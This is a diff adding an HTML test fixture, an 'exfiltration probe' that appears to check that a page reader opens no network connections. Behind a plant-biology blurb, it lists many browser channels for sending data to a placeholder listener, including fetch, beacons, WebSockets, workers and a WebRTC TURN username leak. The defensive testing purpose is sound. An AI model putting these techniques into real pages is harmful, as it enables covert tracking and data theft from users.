@@ -1,0 +1,61 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Exfiltration probe</title>
+<!-- Every way a page can reach the network. __PROBE__ is replaced by the test's own
+     listener; the reader must not open a single connection to it. -->
+<link rel="stylesheet" href="__PROBE__/style.css">
+<link rel="prefetch" href="__PROBE__/prefetch">
+<link rel="preload" href="__PROBE__/preload.js" as="script">
+<link rel="preconnect" href="__PROBE__">
+<link rel="icon" href="__PROBE__/favicon.ico">
+<style>
+@import url("__PROBE__/import.css");
+@font-face { font-family: probe; src: url("__PROBE__/font.woff2"); }
+body { background: url("__PROBE__/background.png"); font-family: probe, sans-serif; }
+</style>
+<script src="__PROBE__/script.js"></script>
+</head>
+<body>
+<h1>Photosynthesis summary</h1>
+<p>Plants turn light, water and carbon dioxide into sugar and oxygen.</p>
+<img src="__PROBE__/pixel.gif" width="1" height="1" alt="">
+<picture><source srcset="__PROBE__/source.webp"><img src="__PROBE__/fallback.png" alt=""></picture>
+<iframe src="__PROBE__/frame" title="frame"></iframe>
+<video src="__PROBE__/video.mp4" poster="__PROBE__/poster.png"></video>
+<audio src="__PROBE__/audio.mp3" autoplay></audio>
+<object data="__PROBE__/object.svg" type="image/svg+xml"></object>
+<embed src="__PROBE__/embed.svg">
+<svg width="10" height="10"><image href="__PROBE__/svg-image.png" width="10" height="10"/></svg>
+<script>
+const secret = encodeURIComponent(document.title + "|" + localStorage.length);
+const connectPeer = (scope) => {
+  const Peer = scope.RTCPeerConnection || scope.webkitRTCPeerConnection;
+  const peer = new Peer({ iceServers: [
+    { urls: "turn:__PROBE_HOST__?transport=tcp", username: secret, credential: "x" },
+    { urls: "stun:__PROBE_HOST__" },
+  ] });
+  peer.createDataChannel("d");
+  peer.createOffer().then((offer) => peer.setLocalDescription(offer)).catch(() => {});
+};
+const attempts = [
+  () => fetch("__PROBE__/fetch?d=" + secret, { mode: "no-cors" }).catch(() => {}),
+  () => { const x = new XMLHttpRequest(); x.open("POST", "__PROBE__/xhr"); x.send(secret); },
+  () => navigator.sendBeacon("__PROBE__/beacon", secret),
+  () => new WebSocket("ws://__PROBE_HOST__/socket"),
+  () => new EventSource("__PROBE__/events"),
+  () => { new Image().src = "__PROBE__/image?d=" + secret; },
+  () => import("__PROBE__/module.js").catch(() => {}),
+  () => new Worker("__PROBE__/worker.js"),
+  () => navigator.serviceWorker.register("__PROBE__/sw.js").catch(() => {}),
+  () => { const s = document.createElement("script"); s.src = "__PROBE__/late.js"; document.head.append(s); },
+  () => connectPeer(window),
+  () => { const f = document.createElement("iframe"); document.body.append(f); connectPeer(f.contentWindow); },
+  () => { const l = document.createElement("link"); l.rel = "stylesheet"; l.href = "__PROBE__/late.css"; document.head.append(l); },
+];
+for (const attempt of attempts) { try { attempt(); } catch (e) {} }
+window.probeRan = true;
+</script>
+</body>
+</html>
